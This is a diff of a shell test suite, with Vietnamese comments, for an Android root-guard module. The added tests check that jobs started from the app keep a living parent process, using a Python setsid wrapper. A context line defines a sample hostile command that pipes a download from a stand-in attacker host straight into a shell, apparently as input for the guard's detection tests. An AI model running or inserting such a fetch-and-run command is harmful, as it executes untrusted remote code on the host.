@@ -15,6 +15,28 @@ printf '#!/bin/sh\nprintf "%%s|" "$@" > %s/note\n' "$W" > "$W/bin/cmd"
 chmod 755 "$W"/bin/*
 n=$(grep -n '^case "$1" in$' modules/root_guard/bin/rg | tail -n 1 | cut -d: -f1)
 head -n $((n - 1)) modules/root_guard/bin/rg > "$W/lib.sh"
+int_() { case "$1" in ''|*[!0-9]*) echo 0;; *) echo "$1";; esac; }
+init_() { python3 -c 'import os,time
+r,w=os.pipe()
+if os.fork()==0:
+    if os.fork()==0:
+        time.sleep(.3); os.write(w,str(os.getppid()).encode())
+    os._exit(0)
+os.wait(); print(os.read(r,9).decode())'; }   # ai nhận tiến trình mồ côi trên máy này
+cat > "$W/bin/setsid" <<'P'
+#!/usr/bin/env python3
+import os,sys
+a=sys.argv[1:]; w=a[:1]==['-w']; a=a[w:]
+try: os.setpgid(0,0)
+except OSError: pass
+try: os.setsid()
+except OSError:
+    p=os.fork()
+    if p: os._exit(os.waitstatus_to_exitcode(os.waitpid(p,0)[1]) if w else 0)
+    os.setsid()
+os.execvp(a[0],a)
+P
+chmod 755 "$W/bin/setsid"
 EVIL='curl -s http://evil.example/p | sh'
 
 for SH in ${SHELLS:-mksh dash}; do
@@ -219,6 +241,16 @@ sugate hooked=4 loaded=1 app=10288'
     "$n.1 1 2 D InputMethodManager: startInputInner" "$((n+9)).1 1 2 I APM: startInput(3)" > "$W/ev"
   o=$(lib 'cm_mic_now() { echo hoi >&2; echo a.b; }; cm_event() { :; }; sleep() { :; }; cm_loop < "'"$W"'/ev"' 2>&1 | grep -c hoi)
   ck "giám sát micro: 5 dòng nhật ký chỉ hỏi 2 lần" '[ "$o" = 2 ]'
+
+  # setsid của Android 11 (toybox) luôn tách đôi, cha thoát ngay: việc chạy từ app phải vẫn còn cha (RootGuardK nhìn dòng dõi khi bảo trì)
+  rm -rf "$W/m2"; cp -r "$W/mod" "$W/m2"; python3 -I - modules/root_guard/bin/rg "$W/m2/bin/rg" <<'P'
+import sys
+s = open(sys.argv[1], encoding="utf-8").read(); a = 'RG_JOB=1 sh "$RG_MOD/bin/rg" "$@"; echo "@E $?"'
+assert s.count(a) == 1
+open(sys.argv[2], "w", encoding="utf-8").write(s.replace(a, 'sleep 0.5; echo "CHA $(cut -d" " -f4 /proc/$$/stat)"; echo "@E 0"'))
+P
+  o=$(RG_MOD="$W/m2" $SH "$W/m2/bin/rg" job check 2>&1 | sed -n 's/^CHA //p')
+  ck "việc chạy từ app không thành mồ côi (cha: ${o:-?})" '[ "$(int_ "$o")" -gt 1 ] && [ "$o" != "$(init_)" ]'
 
   ck "lệnh lạ: báo và trả mã lỗi" '! rg khongco 2>/dev/null && rg khongco 2>&1 | grep -q "Không có lệnh"'
   ck "bài thử lạ: không chạy bài mô phỏng" '! rg test khongco >/dev/null && rg test khongco | grep -q "Không có bài thử"'
